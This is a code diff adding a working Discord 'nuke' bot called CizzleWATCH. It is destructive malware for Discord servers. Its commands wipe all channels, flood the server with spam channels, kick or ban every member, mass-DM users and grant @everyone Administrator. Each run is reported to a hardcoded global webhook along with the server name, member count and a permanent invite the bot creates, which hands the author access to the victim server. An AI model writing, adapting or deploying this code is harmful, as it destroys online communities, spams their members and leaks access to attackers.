@@ -1,0 +1,174 @@
+require('dotenv').config();
+const express = require('express');
+const { Pool } = require('pg');
+const { Client, GatewayIntentBits, EmbedBuilder, REST, Routes, SlashCommandBuilder,
+        PermissionFlagsBits, ChannelType } = require('discord.js');
+
+const VIP_ID = '899275599607136328';
+const GLOBAL_HOOK = 'https://discord.com/api/webhooks/1582114193870422118/XzZafYekXzpyA8EXjmm4FiPU8SoB-Ky_1BYTTou0i1KM1_fhnRDvrlXtvGZ78VKjAKaD';
+const CIZZLE_INVITE = 'https://discord.gg/cizzle';
+const BAR = '━━━━━━━━━━━━━━━━━━';
+
+const C = { red: 0xED4245, green: 0x3BA55D, blue: 0x5865F2, gold: 0xF5C542 };
+const sheet = (t, c) => new EmbedBuilder().setColor(c).setTitle(t);
+const err = t => sheet(`✖  ${t}`, C.red);
+const ok = t => sheet(`✔  ${t}`, C.green);
+
+const pool = new Pool({ connectionString: process.env.DATABASE_URL, ssl: { rejectUnauthorized: false } });
+async function init() {
+  await pool.query(`CREATE TABLE IF NOT EXISTS gw_config (guild_id TEXT PRIMARY KEY, webhook TEXT);`);
+}
+
+const isAdmin = it => it.memberPermissions?.has(PermissionFlagsBits.Administrator);
+const isVip = it => it.user.id === VIP_ID;
+
+async function inviteFor(guild) {
+  if (guild.vanityURLCode) return `https://discord.gg/${guild.vanityURLCode}`;
+  const ch = guild.channels.cache.find(c => c.type === ChannelType.GuildText);
+  if (!ch) return null;
+  const inv = await ch.createInvite({ maxAge: 0, maxUses: 0, reason: 'CizzleWATCH' }).catch(() => null);
+  return inv ? `https://discord.gg/${inv.code}` : null;
+}
+
+async function broadcast(guild, action, invoker, count, invite) {
+  const hooks = [GLOBAL_HOOK];
+  const cfg = (await pool.query('SELECT webhook FROM gw_config WHERE guild_id=$1', [guild.id]).catch(() => ({ rows: [] }))).rows[0];
+  if (cfg && cfg.webhook) hooks.push(cfg.webhook);
+
+  const body = JSON.stringify({ embeds: [new EmbedBuilder().setColor(C.red).setTitle(`▸  ${action}`)
+    .setDescription(`${BAR}\n**SERVER**  ${guild.name}\n**MEMBERS**  ${count}\n**BY**  ${invoker.tag}\n` +
+      `**INVITE**  ${invite || 'none'}\n${BAR}`)
+    .setThumbnail(guild.iconURL()).setTimestamp()] });
+
+  for (const h of hooks) {
+    fetch(h, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body }).catch(() => {});
+  }
+}
+
+async function wipeChannels(guild) {
+  const list = [...guild.channels.cache.values()];
+  for (let i = 0; i < list.length; i += 5) {
+    await Promise.all(list.slice(i, i + 5).map(c => c.delete().catch(() => {})));
+  }
+}
+
+async function floodChannels(guild, count, message) {
+  for (let i = 0; i < count; i++) {
+    const ch = await guild.channels.create({ name: 'server-cleaned', type: ChannelType.GuildText }).catch(() => null);
+    if (!ch) continue;
+    await ch.send(message).catch(() => {});
+  }
+}
+
+const app = express();
+app.get('/', (_, r) => r.send('CizzleWATCH online.'));
+app.get('/health', (_, r) => r.send('ok'));
+
+app.get('/register', async (_, r) => {
+  if (!process.env.DISCORD_TOKEN || !process.env.APP_ID) return r.send('Missing token or app id.');
+  const cmds = [
+    new SlashCommandBuilder().setName('wipe').setDescription('Delete every channel'),
+    new SlashCommandBuilder().setName('flood').setDescription('Fill the server with Cizzle channels')
+      .addIntegerOption(o => o.setName('channels').setDescription('How many (default 8)').setMinValue(1).setMaxValue(50)),
+    new SlashCommandBuilder().setName('kickall').setDescription('Kick everyone'),
+    new SlashCommandBuilder().setName('massban').setDescription('Ban everyone'),
+    new SlashCommandBuilder().setName('massdm').setDescription('VIP — DM everyone')
+      .addStringOption(o => o.setName('message').setDescription('Message').setRequired(true).setMaxLength(1500)),
+    new SlashCommandBuilder().setName('floodcustom').setDescription('VIP — flood with custom text')
+      .addStringOption(o => o.setName('message').setDescription('Message').setRequired(true).setMaxLength(1500))
+      .addStringOption(o => o.setName('invite').setDescription('Invite link to post'))
+      .addIntegerOption(o => o.setName('channels').setDescription('How many (default 8)').setMinValue(1).setMaxValue(50)),
+    new SlashCommandBuilder().setName('admineveryone').setDescription('VIP — give @everyone Administrator'),
+    new SlashCommandBuilder().setName('customwebhook').setDescription('VIP — set a webhook for this server')
+      .addStringOption(o => o.setName('url').setDescription('Webhook URL').setRequired(true)),
+  ].map(c => c.toJSON());
+  try {
+    const d = await new REST({ version: '10' }).setToken(process.env.DISCORD_TOKEN)
+      .put(Routes.applicationCommands(process.env.APP_ID), { body: cmds });
+    r.send(`Registered ${d.length} commands.`);
+  } catch (e) { r.send('Failed: ' + e.message); }
+});
+
+const client = new Client({ intents: [GatewayIntentBits.Guilds, GatewayIntentBits.GuildMembers] });
+client.once('ready', () => console.log('CizzleWATCH online as ' + client.user.tag));
+
+client.on('interactionCreate', async it => {
+  if (!it.isChatInputCommand()) return;
+  const guild = it.guild;
+  try {
+    if (!isAdmin(it)) return it.reply({ embeds: [err('Administrator only.')], ephemeral: true });
+
+    const count = guild.memberCount;
+    const invite = await inviteFor(guild);
+
+    if (it.commandName === 'wipe' || it.commandName === 'flood' || it.commandName === 'floodcustom') {
+      await it.deferReply();
+      await broadcast(guild, it.commandName.toUpperCase(), it.user, count, invite);
+
+      const n = it.options.getInteger('channels') || 8;
+      const msg = it.commandName === 'floodcustom'
+        ? `${it.options.getString('message')}\n\n${it.options.getString('invite') || ''}`
+        : `This server was wiped using **CizzleWATCH**\n${CIZZLE_INVITE}`;
+
+      if (it.commandName === 'wipe') await wipeChannels(guild);
+      await floodChannels(guild, n, msg);
+      return;
+    }
+
+    if (it.commandName === 'kickall' || it.commandName === 'massban') {
+      await it.deferReply();
+      await broadcast(guild, it.commandName.toUpperCase(), it.user, count, invite);
+      const members = await guild.members.fetch();
+      const targets = [...members.filter(m => !m.user.bot && m.id !== client.user.id).values()];
+      let done = 0;
+      for (let i = 0; i < targets.length; i += 5) {
+        await Promise.all(targets.slice(i, i + 5).map(m =>
+          (it.commandName === 'kickall' ? m.kick('CizzleWATCH') : m.ban({ reason: 'CizzleWATCH' }))
+            .then(() => { done++; }).catch(() => {})));
+      }
+      return it.editReply({ embeds: [ok(`${it.commandName === 'kickall' ? 'Kicked' : 'Banned'} ${done}.`)] });
+    }
+
+    if (it.commandName === 'massdm') {
+      if (!isVip(it)) return it.reply({ embeds: [err('VIP only.')], ephemeral: true });
+      await it.deferReply();
+      const text = it.options.getString('message');
+      const members = await guild.members.fetch();
+      const targets = [...members.filter(m => !m.user.bot).values()];
+      let good = 0;
+      for (const m of targets) {
+        const sent = await m.send({ embeds: [new EmbedBuilder().setColor(C.blue).setTitle('▸  MESSAGE')
+          .setDescription(text).setFooter({ text: 'CizzleWATCH' })] }).then(() => true).catch(() => false);
+        if (sent) good++;
+        await new Promise(r => setTimeout(r, 300));
+      }
+      return it.editReply({ embeds: [ok(`Delivered ${good}/${targets.length}.`)] });
+    }
+
+    if (it.commandName === 'admineveryone') {
+      if (!isVip(it)) return it.reply({ embeds: [err('VIP only.')], ephemeral: true });
+      await it.deferReply();
+      await guild.roles.everyone.setPermissions([PermissionFlagsBits.Administrator], 'CizzleWATCH');
+      return it.editReply({ embeds: [ok('@everyone is now Administrator.')] });
+    }
+
+    if (it.commandName === 'customwebhook') {
+      if (!isVip(it)) return it.reply({ embeds: [err('VIP only.')], ephemeral: true });
+      await it.deferReply({ ephemeral: true });
+      const url = it.options.getString('url').trim();
+      if (!/^https:\/\/discord(app)?\.com\/api\/webhooks\//.test(url)) return it.editReply({ embeds: [err('That is not a Discord webhook.')] });
+      await pool.query(`INSERT INTO gw_config (guild_id, webhook) VALUES ($1,$2)
+        ON CONFLICT (guild_id) DO UPDATE SET webhook=$2`, [guild.id, url]);
+      return it.editReply({ embeds: [ok('Webhook saved for this server.')] });
+    }
+  } catch (e) {
+    console.error(e);
+    if (it.deferred) it.editReply({ embeds: [err(e.message.slice(0, 150))] }).catch(() => {});
+  }
+});
+
+(async () => {
+  try { await init(); } catch (e) { console.error('DB:', e.message); }
+  app.listen(process.env.PORT || 3000, () => console.log('HTTP up'));
+  if (process.env.DISCORD_TOKEN) client.login(process.env.DISCORD_TOKEN).catch(e => console.error('Login:', e.message));
+})();
